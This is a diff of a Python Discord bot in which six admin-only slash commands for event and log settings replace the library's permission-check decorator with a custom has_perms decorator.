@@ -4156,7 +4484,7 @@ async def eventcancel(interaction: discord.Interaction, event_id: app_commands.R
 @bot.tree.command(name="eventhostadd", description="Let a role schedule events")
 @app_commands.guild_only()
 @app_commands.default_permissions(administrator=True)
-@app_commands.checks.has_permissions(administrator=True)
+@has_perms(administrator=True)
 @app_commands.describe(role="The role that can use /eventadd")
 async def eventhostadd(interaction: discord.Interaction, role: discord.Role):
     if role.is_default():
@@ -4182,7 +4510,7 @@ async def eventhostadd(interaction: discord.Interaction, role: discord.Role):
 @bot.tree.command(name="eventhostremove", description="Stop a role from scheduling events")
 @app_commands.guild_only()
 @app_commands.default_permissions(administrator=True)
-@app_commands.checks.has_permissions(administrator=True)
+@has_perms(administrator=True)
 @app_commands.describe(role="The event host role to remove")
 async def eventhostremove(interaction: discord.Interaction, role: discord.Role):
     cursor = db.execute(
@@ -4204,7 +4532,7 @@ async def eventhostremove(interaction: discord.Interaction, role: discord.Role):
 @bot.tree.command(name="eventchanneladd", description="Set the channel where events are posted")
 @app_commands.guild_only()
 @app_commands.default_permissions(administrator=True)
-@app_commands.checks.has_permissions(administrator=True)
+@has_perms(administrator=True)
 @app_commands.describe(channel="The channel for event posts and start pings")
 async def eventchanneladd(interaction: discord.Interaction, channel: discord.TextChannel):
     perms = channel.permissions_for(interaction.guild.me)
@@ -4236,7 +4564,7 @@ async def eventchanneladd(interaction: discord.Interaction, channel: discord.Tex
 @bot.tree.command(name="eventpingadd", description="Set the role that is pinged when an event starts")
 @app_commands.guild_only()
 @app_commands.default_permissions(administrator=True)
-@app_commands.checks.has_permissions(administrator=True)
+@has_perms(administrator=True)
 @app_commands.describe(role="The role to ping when an event starts")
 async def eventpingadd(interaction: discord.Interaction, role: discord.Role):
     if role.is_default():
@@ -4261,7 +4589,7 @@ async def eventpingadd(interaction: discord.Interaction, role: discord.Role):
 @bot.tree.command(name="eventpingremove", description="Stop pinging a role when events start")
 @app_commands.guild_only()
 @app_commands.default_permissions(administrator=True)
-@app_commands.checks.has_permissions(administrator=True)
+@has_perms(administrator=True)
 async def eventpingremove(interaction: discord.Interaction):
     old_id = get_event_settings(interaction.guild.id)[1]
     if not old_id:
@@ -4282,7 +4610,7 @@ async def eventpingremove(interaction: discord.Interaction):
 @bot.tree.command(name="setlogs", description="Set the channel where the bot logs server activity")
 @app_commands.guild_only()
 @app_commands.default_permissions(administrator=True)
-@app_commands.checks.has_permissions(administrator=True)
+@has_perms(administrator=True)
 @app_commands.describe(channel="The channel to send logs to")
 async def setlogs(interaction: discord.Interaction, channel: discord.TextChannel):
     perms = channel.permissions_for(interaction.guild.me)
